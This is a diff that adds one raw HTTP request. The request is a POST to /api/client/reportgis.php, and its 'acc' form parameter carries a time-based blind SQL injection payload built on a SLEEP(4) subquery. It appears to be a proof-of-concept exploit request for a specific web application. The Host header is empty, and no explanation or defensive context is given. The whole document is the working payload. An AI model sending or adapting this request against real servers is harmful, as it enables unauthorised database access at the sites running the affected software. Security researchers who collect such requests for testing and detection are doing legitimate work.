@@ -1,0 +1,7 @@
+POST /api/client/reportgis.php HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 58
+User-Agent: Moziilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.212 Safari/537.36
+
+acc=1' AND (SELECT 4068 FROM (SELECT(SLEEP(4)))Vgsc)-- QHH
